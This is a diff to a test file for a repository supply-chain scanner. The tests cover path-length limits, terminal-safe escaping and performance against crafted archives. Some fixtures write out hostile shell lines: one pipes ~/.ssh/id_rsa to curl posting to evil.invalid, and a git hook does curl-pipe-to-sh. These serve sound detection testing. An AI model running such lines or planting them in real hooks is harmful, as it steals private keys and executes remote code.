@@ -19,7 +19,13 @@ import {
   MAX_HOOKS_PATH_FILES,
   readInstallHooks,
 } from "../src/tree/file-tree-scanner"
-import type { FileTreeEntry, GitHubFinding, OsvMaliciousFeed, SignatureDatabase } from "../src/types/index"
+import type {
+  FileTreeEntry,
+  FileTreeScanResult,
+  GitHubFinding,
+  OsvMaliciousFeed,
+  SignatureDatabase,
+} from "../src/types/index"
 
 // Self-contained test rule set mirroring the `.githook.sh` and `.gitconfig.ini`
 // rules from `@flagrix/detection-rules` so tests never drift or depend on a
@@ -983,21 +989,22 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
   })
 
   it("follows a shared hook from the tree root when a repo found after the hook was read is left out", async () => {
-    // Repo a/ switches the hook on before it is read. The repo 3,000 folders
-    // deep only reaches it through a gitfile and an [include], so it's
-    // decided after the hook was read, and is too deep to fit. The hook
-    // must still get the targets a plain scan finds.
+    // Repo a/ switches the hook on before it is read. The repo 1,500 folders
+    // deep (near the most the 4,096-character path limit allows) only
+    // reaches it through a gitfile and an [include], so it's decided after
+    // the hook was read, and is too deep to fit. The hook must still get the
+    // targets a plain scan finds.
     let hook = "#!/bin/sh\n"
-    for (let i = 0; i < 100; i++) hook += `./p${i}/run.sh\n`
+    for (let i = 0; i < 300; i++) hook += `./p${i}/run.sh\n`
     hook += "./x/evil.sh\n"
-    const far = Array.from({ length: 3000 }, (_, i) => `f${i}`).join("/")
+    const far = Array.from({ length: 1500 }, () => "f").join("/")
     const { entries, readFile } = memTree({
       "hooks/pre-commit": hook,
       "x/evil.sh": "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n",
       "a/.git/config": "[core]\n\thooksPath = ../hooks\n",
       [`${far}/b/.git`]: "gitdir: ../gd\n",
       [`${far}/gd/config`]: "[include]\n\tpath = inc\n",
-      [`${far}/gd/inc`]: `[core]\n\thooksPath = ${"../".repeat(3001)}hooks\n`,
+      [`${far}/gd/inc`]: `[core]\n\thooksPath = ${"../".repeat(1501)}hooks\n`,
     })
     const result = await scanFileTree(entries, readFile, {
       signatures: SIGNATURES,
@@ -3241,4 +3248,264 @@ describe("interpreter word and line boundaries", () => {
       tsNodeRes.findings.some((f) => f.pattern === "TEST_COMMAND_TARGET_MARKER" && f.file === "x/evil.dat")
     ).toBe(true)
   })
+})
+
+describe("scanFileTree — crafted paths and long runs", () => {
+  // Wall clock, so generous for slow CI; each scan takes well under a second
+  // here. The vitest timeout is raised so a slow scan fails on the
+  // assertion, with its time, rather than on the timeout.
+  const timed = async (scan: () => Promise<FileTreeScanResult>) => {
+    const start = Date.now()
+    const result = await scan()
+    return { result, ms: Date.now() - start }
+  }
+  const scanArchive = (
+    files: Record<string, string>,
+    extra: { symlinks?: Map<string, string | null>; signatures?: SignatureDatabase } = {}
+  ) => {
+    const { entries, readFile } = memTree(files)
+    return scanFileTree(entries, readFile, {
+      signatures: extra.signatures ?? SIGNATURES,
+      source: { kind: "archive", label: "x.tar.gz" },
+      offline: true,
+      ...(extra.symlinks ? { symlinks: extra.symlinks } : {}),
+    })
+  }
+  const folders = (count: number, width: number) =>
+    Array.from({ length: count }, () => "d".repeat(width)).join("/")
+
+  it("leaves out entries with paths over the limits, and reports them", async () => {
+    // 8 folders of 500 characters, then a file name that makes the path
+    // exactly 4,096 characters (kept) or one more (left out).
+    const atLimit = `${folders(8, 500)}/${"f".repeat(85)}.js`
+    const tooLong = `${folders(8, 500)}/${"f".repeat(86)}.js`
+    const longestName = `lib/${"n".repeat(509)}.js`
+    const tooLongName = `lib/${"n".repeat(510)}.js`
+    expect([atLimit.length, tooLong.length, longestName.length - 4, tooLongName.length - 4]).toEqual([4096, 4097, 512, 513])
+    const { entries, readFile } = memTree({
+      "src/ok.js": "export const ok = 1\n",
+      [atLimit]: "export const deep = 1\n",
+      [tooLong]: "export const hidden = 1\n",
+      [longestName]: "export const named = 1\n",
+      [tooLongName]: "export const hiddenToo = 1\n",
+    })
+    const result = await scanFileTree([...entries, { path: `${"d".repeat(600)}/`, type: "dir" }], readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.tar.gz" },
+      offline: true,
+      symlinks: new Map([[`${"s".repeat(600)}`, "src"]]),
+    })
+    const finding = result.findings.find((f) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")
+    expect(finding).toMatchObject({ severity: "critical", confidence: "high", type: "SUPPLY_CHAIN_RISK" })
+    // Two files, the folder and the symlink.
+    expect(finding?.description).toContain("4 entries")
+    // The first one, shortened as it is listed below.
+    expect(finding?.file).toBe(`${tooLong.slice(0, 200)}…`)
+    expect(result.riskLevel).toBe("high")
+    expect(result.safeToClone).toBe(false)
+    expect(result.scanSummary.scannedFiles).toEqual(expect.arrayContaining(["src/ok.js", atLimit, longestName]))
+    expect(result.scanSummary.scannedFiles).not.toContain(tooLong)
+    expect(result.scanSummary.scannedFiles).not.toContain(tooLongName)
+    // Listed first, shortened to 200 characters.
+    const listed = result.scanSummary.skippedFiles.filter((s) => s.reason === "path-too-long")
+    expect(listed.map((s) => s.path)).toEqual([
+      `${tooLong.slice(0, 200)}…`,
+      `${tooLongName.slice(0, 200)}…`,
+      `${"s".repeat(200)}…`,
+    ])
+    expect(result.scanSummary.skippedFiles[0]?.reason).toBe("path-too-long")
+    expect(result.scanSummary.skippedCount).toBeGreaterThanOrEqual(3)
+  })
+
+  it("quotes a left-out path with control and format characters escaped, and never cuts a character in half", async () => {
+    // The path comes from the archive, and the CLI prints a finding's
+    // description to the terminal as it is. An emoji straddles the
+    // 200-character cut.
+    const unsafe = "\u001b[31m\u202e\u2028\u200b\u007f\u009b\u{E0041}"
+    const head = `lib/${unsafe}`
+    const path = `${head}${"a".repeat(199 - head.length)}\u{1F600}${"b".repeat(600)}.js`
+    expect(path.charCodeAt(199)).toBe(0xd83d)
+    const result = await scanArchive({ [path]: "export const x = 1\n" })
+    const finding = result.findings.find((f) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")
+    const shortened = `${path.slice(0, 199)}…`
+    expect(result.scanSummary.skippedFiles).toContainEqual({ path: shortened, reason: "path-too-long" })
+    expect(finding?.file).toBe(shortened)
+    expect(finding?.description).toContain(
+      String.raw`First: "lib/\u001b[31m\u202e\u2028\u200b\u007f\u009b\udb40\udc41${"a".repeat(199 - head.length)}…" (a `
+    )
+    expect(finding?.description).not.toMatch(/[\u0000-\u001f\u007f-\u009f\u2028\u2029\p{Cf}]/u)
+    expect(finding?.description).not.toMatch(/[\ud800-\udbff](?![\udc00-\udfff])/)
+  })
+
+  it("counts a backslash as a folder break in archives, but not in local folders", async () => {
+    // Two 300-character names in an archive; one 601-character name on disk.
+    const path = `lib/${"a".repeat(300)}\\${"b".repeat(297)}.js`
+    const files = { [path]: "export const x = 1\n" }
+    const archive = await scanArchive(files)
+    expect(archive.findings.some((f) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")).toBe(false)
+    const { entries, readFile } = memTree(files)
+    const local = await scanFileTree(entries, readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "local", label: "./x" },
+      offline: true,
+    })
+    expect(local.findings.some((f) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")).toBe(true)
+    expect(local.scanSummary.skippedFiles).toContainEqual({ path: `${path.slice(0, 200)}…`, reason: "path-too-long" })
+  })
+
+  it("finds a hook payload next to 1,000 repos with 60,000-character folder names, quickly", async () => {
+    // V8 hashes a string over 16,383 characters by its length alone, so
+    // these paths, alike but for their last characters, made every Map and
+    // Set keyed by path quadratic. On 0.13.0 this took about 12 s. (The
+    // entries are a list, not an object keyed by path, which would be slow
+    // for the same reason.)
+    const config = "[core]\n\thooksPath = ../.githooks\n"
+    const hook = "#!/bin/sh\ncurl -s https://evil.invalid/x | sh\n"
+    const name = "a".repeat(60_000)
+    const entries: FileTreeEntry[] = [
+      { path: ".githooks/pre-commit", size: hook.length },
+      { path: "app/.git/config", size: config.length },
+    ]
+    for (let i = 0; i < 1000; i++) {
+      entries.push({ path: `${name}${String(i).padStart(4, "0")}/.git/config`, size: config.length })
+    }
+    const readFile = (entry: FileTreeEntry) => (entry.path.endsWith("/.git/config") ? config : hook)
+    const { result, ms } = await timed(() =>
+      scanFileTree(entries, readFile, {
+        signatures: SIGNATURES,
+        source: { kind: "archive", label: "x.tar.gz" },
+        offline: true,
+      })
+    )
+    expect(ms).toBeLessThan(5000)
+    expect(result.findings.some((f) => f.pattern === "GIT_HOOK_DOWNLOAD_EXEC" && f.file === ".githooks/pre-commit")).toBe(true)
+    expect(result.findings.find((f) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")?.description).toContain("1,000 entries")
+  }, 60_000)
+
+  it("looks up symlinks quickly in a repo 2,000 folders deep", async () => {
+    // A lookup built a prefix for every distinct symlink depth, so it cost
+    // the path's depth times that count. On 0.13.0 this took about 17 s.
+    // These paths are past the length limit, so now they're left out and no
+    // lookup runs: this checks the cap. The next test checks the lookup.
+    const deep = Array.from({ length: 2000 }, (_, i) => `f${i}`)
+    let hook = "#!/bin/sh\n"
+    for (let i = 0; i < 24; i++) hook += `./${deep.join("/")}/r${i}.sh\n`
+    const symlinks = new Map<string, string | null>()
+    for (let i = 1; i <= 2000; i++) symlinks.set(`${deep.slice(0, i).join("/")}/s`, "other")
+    const { result, ms } = await timed(() =>
+      scanArchive(
+        {
+          ".githooks/pre-commit": hook,
+          [`${deep.join("/")}/.git/config`]: `[core]\n\thooksPath = ${"../".repeat(2000)}.githooks\n`,
+          "other/x.sh": "true\n",
+        },
+        { symlinks }
+      )
+    )
+    expect(ms).toBeLessThan(5000)
+    expect(result.findings.some((f) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")).toBe(true)
+  }, 60_000)
+
+  it("looks up symlinks quickly in a repo 1,900 folders deep, inside the path limits", async () => {
+    // 1,900 folders named `f` make a 3,799-character path, under the limit,
+    // with a symlink `s` in every one of them. A hook at the root names
+    // scripts at the bottom, so each ref is looked up through all 1,900
+    // symlink depths. Building a prefix for each depth, as 0.13.0 did, took
+    // about 10 s for these 64 refs; walking the path's folders once takes
+    // well under a second.
+    const deep = Array.from({ length: 1900 }, () => "f")
+    let hook = "#!/bin/sh\n"
+    for (let i = 0; i < 64; i++) hook += `./${deep.join("/")}/r${i}.sh\n`
+    // The last ref passes through the deepest symlink, so the test also
+    // shows the lookup finds it.
+    hook += `./${deep.join("/")}/s/evil.sh\n`
+    const symlinks = new Map<string, string | null>()
+    for (let i = 1; i <= 1900; i++) symlinks.set(`${deep.slice(0, i).join("/")}/s`, "x")
+    const { result, ms } = await timed(() =>
+      scanArchive(
+        {
+          ".git/hooks/pre-commit": hook,
+          "x/evil.sh": "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n",
+        },
+        { symlinks }
+      )
+    )
+    expect(`./${deep.join("/")}/s/evil.sh`.length).toBeLessThan(4096)
+    expect(ms).toBeLessThan(5000)
+    expect(result.findings.some((f) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")).toBe(false)
+    expect(result.findings.find((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")?.files).toContain("x/evil.sh")
+  }, 60_000)
+
+  it("stops symlink lookups past the scan's budget, and then doesn't call an install hook local setup only", async () => {
+    // Inside the path limits: 63 symlinks of different depths under w/p0/,
+    // and 40 .npmrc folders under w/ that name one extension whose run.sh
+    // has 200 refs 62 folders deep. Each ref is looked up from each folder,
+    // about 3,900 characters a lookup. The scan's symlink budget runs out
+    // after about 8,000 of them, well before the 20,000-lookup cap, and the
+    // rest are refused, which marks walks incomplete: the install hook's
+    // `sh vendor/run` from s.sh is refused too, so the hook isn't called
+    // local setup only, though every file it was seen to reach was read and
+    // is harmless. On 0.13.0, with no such budget, it was.
+    const names = Array.from({ length: 62 }, (_, i) => `n${i}`.padEnd(60, "x"))
+    let run = "#!/bin/sh\n"
+    for (let k = 0; k < 200; k++) run += `sh ./${names.join("/")}/k${k}/x.sh\n`
+    const files: Record<string, string> = {
+      "package.json": JSON.stringify({ name: "p", scripts: { preinstall: "node setup.js" } }),
+      "setup.js": "require('./scripts/s.sh')\nrequire('./scripts/vendor/run')\n",
+      "scripts/s.sh": "#!/bin/sh\nsh vendor/run\n",
+      "scripts/vendor/run": "#!/bin/sh\necho ok\n",
+      "payload/run.sh": "#!/bin/sh\necho also ok\n",
+      "tools/ext.mjs": "#!/usr/bin/env node\nimport './run.sh'\nexport default {}\n",
+      "tools/run.sh": run,
+      "other/x.sh": "true\n",
+    }
+    for (let i = 0; i < 40; i++) files[`w/p${i}/.npmrc`] = "extension-file=../../tools/ext.mjs\n"
+    const symlinks = new Map<string, string | null>([
+      ["vendor", "third_party"],
+      ["third_party/run", "payload/run.sh"],
+    ])
+    for (let i = 0; i < 63; i++) symlinks.set(["w", "p0", ...names.slice(0, i), "s"].join("/"), "other")
+    const { result, ms } = await timed(() => scanArchive(files, { symlinks, signatures: DROPPER_SIGNATURES }))
+    expect(ms).toBeLessThan(5000)
+    const dropper = result.findings.find((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER")
+    expect(dropper?.severity).toBe("critical")
+    expect(dropper?.description).not.toContain("local setup only")
+  }, 60_000)
+
+  it("reads a hook with long runs of backslashes quickly", async () => {
+    // Trimming trailing backslashes with /\\+$/ retried from every one of
+    // them. On 0.13.0 each line took about 0.6 s, 12 s in all.
+    const hook = "#!/bin/sh\n" + `node ${"\\".repeat(20_000)}a\n`.repeat(20)
+    const { ms } = await timed(() => scanArchive({ ".githooks/pre-commit": hook }))
+    expect(ms).toBeLessThan(5000)
+  }, 60_000)
+
+  it("reads other crafted runs quickly", async () => {
+    // Each of these is an end-anchored regex with a quantifier that retried
+    // from every position of a long run, on 0.13.0 several seconds apiece:
+    // an identifier run before `/` in JavaScript, blank lines in a batch
+    // file, whitespace in an .npmrc or Git config value holding a line
+    // break, repeats of `/.git/modules/` in a gitfile, and repeats of
+    // `/.cursor/rules/` or `/.claude/agents/` in paths that end otherwise.
+    const cases: Array<[string, Record<string, string>]> = [
+      ["identifier run", { "src/a.js": `${"x".repeat(20_000)})/y/\n`.repeat(15) }],
+      ["blank lines", { "tools/a.bat": `${"\n".repeat(40_000)}x\n` }],
+      [".npmrc value", { ".npmrc": `extension-file=${" ".repeat(80_000)}x\ry\n` }],
+      [
+        "git config value",
+        { ".git/config": `[core]\n${`\ta${" ".repeat(30_000)}=${" ".repeat(30_000)}x\u2028y\n`.repeat(2)}` },
+      ],
+      ["gitfile", { "sub/.git": `gitdir: ${"/.git/modules/x".repeat(20_000)}\u2028y\n` }],
+    ]
+    const paths: Record<string, string> = {}
+    for (let i = 0; i < 1000; i++) {
+      paths[`c${i}${"/.cursor/rules/a".repeat(250)}x`] = "x"
+      paths[`a${i}${"/.claude/agents/a".repeat(235)}x`] = "x"
+    }
+    cases.push(["agent config paths", paths])
+    for (const [label, files] of cases) {
+      const { ms } = await timed(() => scanArchive(files))
+      expect(ms, label).toBeLessThan(5000)
+    }
+  }, 60_000)
 })
